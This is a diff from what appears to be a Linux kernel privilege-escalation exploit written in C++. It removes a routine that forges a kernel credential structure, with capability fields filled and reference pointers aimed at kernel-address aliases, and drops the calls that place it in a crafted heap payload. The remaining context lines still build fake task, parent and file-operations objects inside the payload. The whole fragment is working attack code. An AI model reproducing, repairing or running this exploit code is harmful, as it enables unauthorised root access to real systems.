@@ -187,46 +187,6 @@ namespace lsprivilege::support {
         memcpy(p + off, &value, sizeof(value));
     }
 
-    static int32_t fill_profile_cred_copy(unsigned char *p, size_t off) {
-        const profile::kernel_offsets *v = profile_values();
-        if (!v || !v->credential.copy_size || v->credential.copy_size > kernel::ORDER3_SIZE ||
-            v->credential.usage_offset + sizeof(uint32_t) > v->credential.copy_size ||
-            v->credential.caps_offset + v->credential.caps_count * sizeof(uint64_t) >
-            v->credential.copy_size) {
-            pr_error("credential copy profile is incomplete\n");
-            return 0;
-        }
-        unsigned char *c = p + off;
-        memset(c, 0, v->credential.copy_size);
-        put32(c, v->credential.usage_offset, v->credential.usage_value);
-        for (uint32_t i = 0; i < v->credential.caps_count; i++) {
-            put64(c, v->credential.caps_offset + i * sizeof(uint64_t), v->credential.caps_value);
-        }
-
-        const std::array<uint32_t, 4> ref_offsets = {
-            v->credential.ref0_offset, v->credential.ref1_offset,
-            v->credential.ref2_offset, v->credential.ref3_offset,
-        };
-        const std::array<uint64_t, 4> ref_images = {
-            v->credential.ref0_image, v->credential.ref1_image,
-            v->credential.ref2_image, v->credential.ref3_image,
-        };
-        if (v->credential.ref_count > ref_offsets.size()) {
-            pr_error("credential reference count %u exceeds the %zu slots\n",
-                     v->credential.ref_count, ref_offsets.size());
-            return 0;
-        }
-        for (size_t i = 0; i < v->credential.ref_count; i++) {
-            if (ref_offsets[i] + sizeof(uint64_t) > v->credential.copy_size) {
-                pr_error("credential reference %zu exceeds configured copy size\n", i);
-                return 0;
-            }
-            put64(c, ref_offsets[i],
-                  session::g_exploit_session.addresses.data_alias(ref_images[i]));
-        }
-        return 1;
-    }
-
     pid_t clone_child(void) {
         pid_t child = static_cast<pid_t>(SYSCHK(syscall(SYS_clone, SIGCHLD, nullptr, nullptr, nullptr, 0)));
         if (child == 0) {
@@ -319,10 +279,8 @@ namespace lsprivilege::support {
         (session::g_exploit_session.heap.current.fake_w0) = payload_base + kernel::W0_OFF;
         (session::g_exploit_session.heap.current.fake_task) = payload_base + fake_task_off;
         uintptr_t default_fops = payload_base + kernel::FOPS_TABLE_OFF;
-        uintptr_t credential_fops =
-                payload_base + (tcp_layout ? kernel::TCP_CRED_COPY_OFF : kernel::CRED_COPY_OFF);
         memory::PayloadWriteLayout write_layout = payload_write_layout(
-            request, base, default_fops, credential_fops,
+            request, base, default_fops,
             session::g_exploit_session.addresses.
             data_alias(session::g_exploit_session.addresses.init_cred_image_addr()));
         (session::g_exploit_session.heap.current.fake_parent) = write_layout.parent;
@@ -433,11 +391,6 @@ namespace lsprivilege::support {
             put64(p, kernel::LEFT_OFF + 0x00, (session::g_exploit_session.heap.current.fake_parent));
             put64(p, kernel::LEFT_OFF + 0x08, 0);
             put64(p, kernel::LEFT_OFF + 0x10, 0);
-
-            if (write_layout.needs_credential_copy &&
-                !fill_profile_cred_copy(p, tcp_layout ? kernel::TCP_CRED_COPY_OFF : kernel::CRED_COPY_OFF)) {
-                return 0;
-            }
         }
         return 1;
     }
